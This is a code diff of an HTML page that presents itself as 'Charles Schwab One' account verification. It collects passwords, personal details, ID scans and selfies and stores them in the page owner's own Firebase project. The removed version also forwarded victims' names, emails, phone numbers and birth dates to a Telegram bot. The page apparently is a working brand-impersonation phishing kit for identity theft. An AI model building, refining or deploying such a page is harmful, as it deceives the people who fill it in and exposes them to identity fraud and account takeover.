@@ -1,24 +1,26 @@
 <!DOCTYPE html>
 <html lang="en">
-<head><meta charset="utf-8">
-    
+<head>
+    <meta charset="utf-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>KYC Verification | Investment Platform</title>
+    
     <!-- Firebase SDKs -->
     <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
     <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-auth-compat.js"></script>
     <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-firestore-compat.js"></script>
     <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-storage-compat.js"></script>
-    
+
     <style>
         /* Theme Matching: Matches index.html Light Mode */
         :root {
-            --primary-color: #0056b3; /* Your primary blue */
+            --primary-color: #0056b3; 
             --secondary-color: #f0f4f8;
             --text-color: #333;
             --border-radius: 8px;
             --input-border: #ccc;
             --error-color: #d9534f;
+            --success-color: #28a745;
         }
 
         body {
@@ -40,11 +42,11 @@
 
         h2 { text-align: center; color: var(--primary-color); margin-bottom: 20px; }
 
-        .step { display: none; }
+        .step { display: none; animation: fadeIn 0.3s ease-in-out; }
         .step.active { display: block; }
 
         label { display: block; margin-bottom: 5px; font-weight: 600; }
-        
+
         input, select, textarea {
             width: 100%;
             padding: 12px;
@@ -78,119 +80,127 @@
         button.secondary { background-color: #6c757d; }
         button:disabled { background-color: #ccc; cursor: not-allowed; }
 
-        .error-msg { color: var(--error-color); font-size: 14px; display: none; margin-bottom: 10px; }
-        
+        .error-msg { color: var(--error-color); font-size: 14px; display: none; margin-bottom: 10px; text-align: center;}
+
         .file-upload-wrapper { margin-bottom: 15px; }
-        .preview-img { max-width: 100px; max-height: 100px; margin-top: 5px; display: none; }
+        .preview-img { max-width: 100px; max-height: 100px; margin-top: 5px; display: none; border: 1px solid #ddd; }
 
         #loadingOverlay {
             position: fixed; top: 0; left: 0; width: 100%; height: 100%;
             background: rgba(255,255,255,0.9); z-index: 1000;
             display: none; justify-content: center; align-items: center;
+            flex-direction: column;
         }
-        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid var(--primary-color); border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid var(--primary-color); border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 10px;}
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
 
-        .success-message { text-align: center; color: green; font-size: 18px; display: none; }
+        .success-message { 
+            text-align: center; 
+            color: var(--success-color); 
+            font-size: 18px; 
+            display: none; 
+            padding: 20px;
+            border: 2px solid var(--success-color);
+            border-radius: 8px;
+            background: #eaffea;
+        }
     </style>
 </head>
 <body>
 
-<div id="loadingOverlay"><div class="spinner"></div></div>
+<div id="loadingOverlay"><div class="spinner"></div><div id="loadingText">Processing...</div></div>
 
 <div class="container">
     <h2>Charles Schwab One</h2>
     <p style="text-align:center; color:#666;">Complete your account setup to start investing.</p>
 
+    <div id="errorMsg" class="error-msg"></div>
+
     <!-- Step 1: Account Creation & Personal Info -->
-    <div id="step1" class="step active">
+    <div class="step active" id="step1">
         <h3>Step 1: Create Account</h3>
         <label>Email Address</label>
-        <input type="email" id="email" placeholder="Enter your email">
+        <input type="email" id="email" placeholder="name@example.com" required>
         
         <label>Password</label>
-        <input type="password" id="password" placeholder="Create a strong password">
+        <input type="password" id="password" placeholder="Min 6 characters" required>
         
         <label>Full Legal Name</label>
-        <input type="text" id="fullName" placeholder="First and Last Name">
-
-        <div class="error-msg" id="errorBox"></div>
-        <button onclick="nextStep(1)">Next: Personal Details</button>
-    </div>
-
-    <!-- Step 2: Contact & Location -->
-    <div id="step2" class="step">
-        <h3>Step 2: Contact Info</h3>
-        <label>Date of Birth</label>
-        <input type="date" id="dob">
-        
-        <label>Phone Number</label>
-        <input type="tel" id="phone" placeholder="+1 (555) 000-0000">
-        
-        <label>Residential Address</label>
-        <input type="text" id="address" placeholder="Street Address">
-        
-        <div style="display:flex; gap:10px;">
-            <input type="text" id="city" placeholder="City" style="flex:1">
-            <input type="text" id="zip" placeholder="Zip Code" style="flex:1">
-        </div>
+        <input type="text" id="fullName" placeholder="John Doe" required>
 
         <div class="btn-group">
-            <button class="secondary" onclick="prevStep(2)">Back</button>
-            <button onclick="nextStep(2)">Next: ID Upload</button>
+            <div></div> <!-- Spacer -->
+            <button onclick="nextStep(2)">Next Step</button>
         </div>
     </div>
 
-    <!-- Step 3: ID Upload -->
-    <div id="step3" class="step">
+    <!-- Step 2: Contact Info -->
+    <div class="step" id="step2">
+        <h3>Step 2: Contact Info</h3>
+        <label>Date of Birth</label>
+        <input type="date" id="dob" required>
+        
+        <label>Phone Number</label>
+        <input type="tel" id="phone" placeholder="(555) 123-4567" required>
+        
+        <label>Residential Address</label>
+        <textarea id="address" rows="3" placeholder="123 Main St, City, State, Zip" required></textarea>
+
+        <div class="btn-group">
+            <button class="secondary" onclick="prevStep(1)">Back</button>
+            <button onclick="nextStep(3)">Next Step</button>
+        </div>
+    </div>
+
+    <!-- Step 3: Verify Identity -->
+    <div class="step" id="step3">
         <h3>Step 3: Verify Identity</h3>
         
         <label>ID Type</label>
         <select id="idType">
-            <option value="passport">Passport</option>
-            <option value="drivers_license">Driver's License</option>
-            <option value="national_id">National ID</option>
+            <option value="DriverLicense">Driver's License</option>
+            <option value="Passport">Passport</option>
+            <option value="StateID">State ID</option>
         </select>
 
         <label>ID Front Image</label>
-        <input type="file" id="idFront" accept="image/*" onchange="previewFile(this, 'previewFront')">
-        <img id="previewFront" class="preview-img">
+        <input type="file" id="idFront" accept="image/*" required>
+        <img id="previewFront" class="preview-img" alt="Preview">
 
         <label>ID Back Image</label>
-        <input type="file" id="idBack" accept="image/*" onchange="previewFile(this, 'previewBack')">
-        <img id="previewBack" class="preview-img">
+        <input type="file" id="idBack" accept="image/*" required>
+        <img id="previewBack" class="preview-img" alt="Preview">
 
         <label>Selfie Photo</label>
-        <input type="file" id="selfie" accept="image/*" onchange="previewFile(this, 'previewSelfie')">
-        <img id="previewSelfie" class="preview-img">
+        <input type="file" id="selfie" accept="image/*" required>
+        <img id="previewSelfie" class="preview-img" alt="Preview">
 
         <div class="btn-group">
-            <button class="secondary" onclick="prevStep(3)">Back</button>
+            <button class="secondary" onclick="prevStep(2)">Back</button>
             <button onclick="submitKYC()">Submit Verification</button>
         </div>
     </div>
 
     <!-- Success Message -->
-    <div id="successMsg" class="success-message">
+    <div class="success-message" id="successMsg">
         <h3>Account Successfully Created!</h3>
         <p>Your documents are being reviewed. You can now log in.</p>
-        <button onclick="window.location.href='index.html'">Go to Login</button>
     </div>
 </div>
 
 <script>
-    // --- CONFIGURATION ---
+    // ---------------------------------------------------------
+    // PASTE YOUR FIREBASE CONFIG HERE
+    // ---------------------------------------------------------
     const firebaseConfig = {
-        apiKey: "YOUR_API_KEY",
-        authDomain: "YOUR_PROJECT.firebaseapp.com",
+        apiKey: "YOUR_API_KEY_HERE",
+        authDomain: "YOUR_PROJECT_ID.firebaseapp.com",
         projectId: "YOUR_PROJECT_ID",
-        storageBucket: "YOUR_PROJECT.appspot.com",
-        messagingSenderId: "SENDER_ID",
-        appId: "APP_ID"
+        storageBucket: "YOUR_PROJECT_ID.appspot.com",
+        messagingSenderId: "YOUR_SENDER_ID",
+        appId: "YOUR_APP_ID"
     };
-
-    const telegramBotToken = "YOUR_TELEGRAM_BOT_TOKEN";
-    const chatId = "YOUR_CHAT_ID";
 
     // Initialize Firebase
     firebase.initializeApp(firebaseConfig);
@@ -198,131 +208,122 @@
     const db = firebase.firestore();
     const storage = firebase.storage();
 
-    // UI Helpers
-    const loading = document.getElementById('loadingOverlay');
-    const errorBox = document.getElementById('errorBox');
-
-    function showLoading(show) { loading.style.display = show ? 'flex' : 'none'; }
-    function showError(msg) { errorBox.textContent = msg; errorBox.style.display = 'block'; }
-
-    function previewFile(input, imgId) {
-        if (input.files && input.files[0]) {
-            const reader = new FileReader();
-            reader.onload = function(e) {
-                const img = document.getElementById(imgId);
-                img.src = e.target.result;
-                img.style.display = 'block';
-            }
-            reader.readAsDataURL(input.files[0]);
-        }
+    // --- UI Logic ---
+    function showError(msg) {
+        const el = document.getElementById('errorMsg');
+        el.textContent = msg;
+        el.style.display = 'block';
+        setTimeout(() => el.style.display = 'none', 5000);
     }
 
-    // Navigation Logic
-    function nextStep(current) {
+    function showLoading(show) {
+        document.getElementById('loadingOverlay').style.display = show ? 'flex' : 'none';
+    }
+
+    // Image Preview Logic
+    ['idFront', 'idBack', 'selfie'].forEach(id => {
+        document.getElementById(id).addEventListener('change', function(e) {
+            const file = e.target.files[0];
+            if(file){
+                const imgId = 'preview' + id.replace(/([A-Z])/g, '$1').replace('preview', ''); // simple mapping
+                const map = {'idFront':'previewFront', 'idBack':'previewBack', 'selfie':'previewSelfie'};
+                const img = document.getElementById(map[id]);
+                const reader = new FileReader();
+                reader.onload = function(e){ img.src = e.target.result; img.style.display = 'block'; };
+                reader.readAsDataURL(file);
+            }
+        });
+    });
+
+    function nextStep(stepNum) {
+        // Simple validation check before moving forward
+        const inputs = document.querySelectorAll(`#step${stepNum-1} input, #step${stepNum-1} select`);
         let valid = true;
-        if (current === 1) {
-            if (!document.getElementById('email').value || !document.getElementById('password').value || !document.getElementById('fullName').value) {
-                showError("Please fill in Email, Password, and Full Name.");
-                return;
-            }
-        } else if (current === 2) {
-            if (!document.getElementById('dob').value || !document.getElementById('phone').value || !document.getElementById('address').value) {
-                showError("Please fill in all contact fields.");
-                return;
-            }
+        inputs.forEach(i => { if(!i.value) valid = false; });
+        
+        if(!valid) {
+            showError("Please fill in all fields.");
+            return;
         }
-        errorBox.style.display = 'none';
-        document.getElementById(`step${current}`).classList.remove('active');
-        document.getElementById(`step${current + 1}`).classList.add('active');
+        
+        document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+        document.getElementById(`step${stepNum}`).classList.add('active');
     }
 
-    function prevStep(current) {
-        document.getElementById(`step${current}`).classList.remove('active');
-        document.getElementById(`step${current - 1}`).classList.add('active');
+    function prevStep(stepNum) {
+        document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+        document.getElementById(`step${stepNum}`).classList.add('active');
     }
 
-    // Core Logic: Sign Up -> Auto Login -> Save Data
+    // --- Firebase Logic ---
+
+    async function uploadFile(file) {
+        if (!file) return null;
+        const path = `kyc/${Date.now()}_${file.name}`;
+        const ref = storage.ref(path);
+        await ref.put(file);
+        return await ref.getDownloadURL();
+    }
+
     async function submitKYC() {
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const fullName = document.getElementById('fullName').value;
+        const dob = document.getElementById('dob').value;
+        const phone = document.getElementById('phone').value;
+        const address = document.getElementById('address').value;
+        const idType = document.getElementById('idType').value;
+
+        // Get files
+        const fFront = document.getElementById('idFront').files[0];
+        const fBack = document.getElementById('idBack').files[0];
+        const fSelfie = document.getElementById('selfie').files[0];
+
+        if(!fFront || !fBack || !fSelfie) {
+            showError("Please upload all 3 images.");
+            return;
+        }
+
         showLoading(true);
+        document.getElementById('loadingText').textContent = "Creating Account...";
+
         try {
-            const email = document.getElementById('step1').querySelector('input[type="email"]').value;
-            const password = document.getElementById('step1').querySelector('input[type="password"]').value;
-            
-            // 1. Create Auth User
+            // 1. Create User in Auth
             const userCredential = await auth.createUserWithEmailAndPassword(email, password);
-            const user = userCredential.user;
+            const uid = userCredential.user.uid;
 
-            // 2. Upload Files
-            const uploadFile = async (file, path) => {
-                if (!file) return null;
-                const ref = storage.ref(`${path}/${file.name}`);
-                await ref.put(file);
-                return await ref.getDownloadURL();
-            };
+            // 2. Upload Images to Storage
+            document.getElementById('loadingText').textContent = "Uploading Documents...";
+            const urlFront = await uploadFile(fFront);
+            const urlBack = await uploadFile(fBack);
+            const urlSelfie = await uploadFile(fSelfie);
 
-            const frontUrl = await uploadFile(document.getElementById('idFront').files[0], `${user.uid}/id_front`);
-            const backUrl = await uploadFile(document.getElementById('idBack').files[0], `${user.uid}/id_back`);
-            const selfieUrl = await uploadFile(document.getElementById('selfie').files[0], `${user.uid}/selfie`);
-
-            // 3. Save to Firestore
-            await db.collection('kyc_verifications').doc(user.uid).set({
-                fullName: document.getElementById('fullName').value,
-                dob: document.getElementById('dob').value,
-                phone: document.getElementById('phone').value,
-                address: document.getElementById('address').value,
-                city: document.getElementById('city').value,
-                zip: document.getElementById('zip').value,
-                idType: document.getElementById('idType').value,
-                idFrontUrl: frontUrl,
-                idBackUrl: backUrl,
-                selfieUrl: selfieUrl,
-                status: 'pending',
+            // 3. Save Data to Firestore
+            await db.collection('users').doc(uid).set({
+                email: email,
+                fullName: fullName,
+                dob: dob,
+                phone: phone,
+                address: address,
+                idType: idType,
+                idFrontUrl: urlFront,
+                idBackUrl: urlBack,
+                selfieUrl: urlSelfie,
+                status: 'pending_review',
                 createdAt: firebase.firestore.FieldValue.serverTimestamp()
             });
 
-            // 4. Send Telegram Notification
-            sendTelegramNotification(user, {
-                name: document.getElementById('fullName').value,
-                email: email,
-                phone: document.getElementById('phone').value,
-                dob: document.getElementById('dob').value,
-                link: `https://console.firebase.google.com/project/${firebaseConfig.projectId}/storage/files` 
-            });
-
-            // 5. Show Success
-            document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
+            // Success
+            showLoading(false);
+            document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
             document.getElementById('successMsg').style.display = 'block';
 
         } catch (error) {
+            showLoading(false);
             console.error(error);
             showError("Error: " + error.message);
-            showLoading(false);
         }
     }
-
-    async function sendTelegramNotification(user, data) {
-        const message = `
-🎉 *New KYC Submission*
-👤 Name: ${data.name}
-📧 Email: ${data.email}
-📞 Phone: ${data.phone}
-📅 DOB: ${data.dob}
-🆔 Status: Pending Review
-        `;
-        await fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: chatId, text: message, parse_mode: 'Markdown' })
-        });
-    }
-
-    // Login Listener (Admin Alert)
-    auth.onAuthStateChanged(async (user) => {
-        if (user) {
-            // Optional: Log login event to DB or Telegram immediately upon reload/login
-            // This ensures we track when they come back later
-        }
-    });
 </script>
 
 </body>
